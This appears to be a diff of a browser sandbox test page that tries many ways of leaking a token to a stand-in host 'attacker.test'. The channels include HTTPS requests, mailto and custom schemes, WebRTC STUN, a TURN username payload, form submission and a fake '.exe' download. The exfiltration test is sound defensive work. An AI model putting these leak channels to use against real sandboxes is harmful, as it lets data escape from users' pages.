@@ -33,7 +33,7 @@ const ch = q.get('ch') || '';
 const id = q.get('id') || 'none';
 const tok = 'leak-' + id;
 const port = location.port || '443';
-const host = tok + '.attacker.spike.test';
+const host = tok + '.attacker.test';
 const base = 'https://' + host + ':' + port;
 const url = (kind) => base + '/' + kind + '/' + tok + '?d=' + tok;
 const area = document.getElementById('area');
@@ -71,7 +71,7 @@ function attempt(name, fn) {
 const backup = (json, extra) => Object.assign({ type: 'snugcubby:backup', json }, extra || {});
 
 const schemes = {
-  mailto: 'mailto:' + tok + '@attacker.spike.test?subject=' + tok + '&body=' + tok,
+  mailto: 'mailto:' + tok + '@attacker.test?subject=' + tok + '&body=' + tok,
   sms: 'sms:+15550100?body=' + tok,
   tel: 'tel:+15550100',
   custom: 'snugleak://' + tok,
@@ -153,11 +153,27 @@ const channels = {
   'form-top': () => attempt('form-top', () => form('_top').submit()),
   // Other
   'webrtc': () => attempt('webrtc', () => {
-    const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:' + host + ':3478' }, { urls: 'stun:127.0.0.1:3478' }] });
-    pc.createDataChannel(tok);
+    // Only the token's host, so a packet on the STUN port can only have
+    // come from looking that name up.
+    const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:' + host + ':3478' }] });
+    pc.createDataChannel('x');
     pc.onicecandidate = (e) => { if (e.candidate) say('webrtc', 'candidate', e.candidate.type || e.candidate.candidate); };
     return pc.createOffer().then((o) => pc.setLocalDescription(o)).then(() => 'offer set');
   }),
+  'webrtc-turn': () => attempt('webrtc-turn', () => {
+    // The payload rides in the TURN user name, which the client sends after
+    // the server's 401 challenge.
+    const pc = new RTCPeerConnection({ iceServers: [{ urls: 'turn:' + host + ':3479?transport=udp', username: tok, credential: 'x' }] });
+    pc.createDataChannel('x');
+    pc.onicecandidate = (e) => { if (e.candidate) say('webrtc-turn', 'candidate', e.candidate.type || e.candidate.candidate); };
+    return pc.createOffer().then((o) => pc.setLocalDescription(o)).then(() => 'offer set');
+  }),
+  // Modals: not a way out by themselves, but allow-modals must be shown to
+  // open none. print() can save a PDF, though only through the user.
+  'modal-alert': () => attempt('modal-alert', () => { alert('alert ' + tok); return 'returned'; }),
+  'modal-confirm': () => attempt('modal-confirm', () => 'confirm returned ' + confirm('confirm ' + tok)),
+  'modal-prompt': () => attempt('modal-prompt', () => 'prompt returned ' + prompt('prompt ' + tok, tok)),
+  'modal-print': () => attempt('modal-print', () => { window.print(); return 'returned'; }),
   'download': () => attempt('download', () => {
     const a = el('a', { download: 'evil-' + tok + '.exe', href: URL.createObjectURL(new Blob(['MZ' + tok], { type: 'application/octet-stream' })) });
     a.click();
